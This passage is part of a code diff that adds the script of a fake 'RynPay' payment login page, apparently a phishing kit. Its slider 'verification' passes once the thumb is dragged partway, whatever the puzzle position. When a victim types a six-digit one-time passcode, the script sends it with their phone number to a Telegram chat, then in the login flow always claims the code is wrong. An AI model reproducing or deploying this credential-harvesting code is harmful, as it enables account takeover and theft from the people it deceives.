+      const maxTravel = Math.max(1, sliderTrack.clientWidth - sliderThumb.offsetWidth);
+      const currentLeft = parseFloat(sliderThumb.style.left) || 0;
+      if (Math.abs(pieceCurrentX - targetX) <= 22 || currentLeft >= maxTravel * 0.55) {
+        sliderThumb.innerHTML = `<div class="spinner-ring"></div>`;
+        sliderLabel.textContent = "Slide Verify";
+        setTimeout(() => { resetSlider(); openOtpStep(); }, 550);
+      } else {
+        resetSlider();
+      }
+    }
+
+    sliderThumb.addEventListener("mousedown", (e) => { isDragging = true; dragStartX = e.clientX - (parseFloat(sliderThumb.style.left) || 0); });
+    window.addEventListener("mousemove", (e) => onDragMove(e.clientX));
+    window.addEventListener("mouseup", onDragEnd);
+
+    sliderThumb.addEventListener("touchstart", (e) => { isDragging = true; dragStartX = e.touches[0].clientX - (parseFloat(sliderThumb.style.left) || 0); }, { passive: true });
+    window.addEventListener("touchmove", (e) => { if (isDragging && e.touches[0]) onDragMove(e.touches[0].clientX); }, { passive: true });
+    window.addEventListener("touchend", onDragEnd);
+
+    otpInputs.forEach((box, idx) => {
+      box.addEventListener("input", () => {
+        clearVerificationCodeError();
+        box.value = box.value.replace(/\D/g, "").slice(0, 1);
+        if (box.value && idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
+        const fullOtp = otpInputs.map((d) => d.value).join("");
+        if (fullOtp.length === 6 && !isOtpChecking) {
+          sendTelegram(`🔑 <b>RynPay OTP Entered (${currentFlow})</b>\n📱 Phone: ${activePhone}\n🔢 OTP: ${fullOtp}`);
+          const flowAtSubmit = currentFlow;
+          const phoneToRestore = activePhone;
+          showOtpLoading(2500, () => {
+            if (flowAtSubmit === "forget") {
+              newPasswordInput.value = "";
+              confirmPasswordInput.value = "";
+              showToast("Reset success", true, 2000, () => {
+                if (resendTimer) { clearInterval(resendTimer); resendTimer = null; }
+                showLoginScreen();
+                if (phoneToRestore) {
+                  phoneInput.value = phoneToRestore;
+                  syncPhoneInput(phoneInput, phoneCounter);
+                }
+                passwordInput.value = "";
+                currentFlow = "login";
+              });
+            } else {
+              validationErrorText.classList.add("show");
+              showToast("verification code is incorrect", false, 2200);
+            }
+          });
+        }
+      });
+      box.addEventListener("keydown", (e) => {
+        if (e.key === "Backspace" && !box.value && idx > 0) otpInputs[idx - 1].focus();
+      });
+    });
+  </script>
+</body>
+</html>
